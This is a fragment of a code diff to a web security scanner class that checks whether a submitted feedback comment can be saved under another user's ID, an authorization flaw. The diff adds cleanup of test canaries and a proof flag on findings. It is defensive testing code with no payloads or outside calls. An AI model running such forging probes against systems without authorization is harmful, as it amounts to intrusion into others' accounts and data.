             return
+        created_canaries.append(canary)
         items = await readback()
         forged = next((i for i in items if isinstance(i, dict)
                        and str(i.get("comment")) == canary), None)
         if not forged:
+            await cleanup_feedback()
             return
         persisted_uid = next((forged[k] for k in forged
                               if k.lower() in ("userid", "user_id",
                                                "authorid", "author_id")),
                              None)
         if persisted_uid is None or str(persisted_uid) != str(other_id):
+            await cleanup_feedback()
             return
         self._add_finding(Finding(
             severity=Severity.HIGH, confidence="VERIFIED",
@@ -1563,6 +2285,7 @@ class AuthFlowScanner(BaseScanner):
                 "proof_attached": True,
             },
         ))
+        await cleanup_feedback()
 
     # -- Wave16 active classes -------------------------------------------
     async def _req_raw(self, session, method: str, url: str,
@@ -1600,6 +2323,10 @@ class AuthFlowScanner(BaseScanner):
             evidence=evidence, url=url, remediation=remediation,
             metadata={
                 "cwe": cwe, "check_id": check_id,
+                # Completed differential proof with controls: generic
+                # replay validators must not hijack/downgrade it
+                # (assignment_proof precedent).
+                "differential_proof": True,
                 "proof": {
                     "validator": validator,
                     "verified_at": datetime.now(timezone.utc).isoformat(),
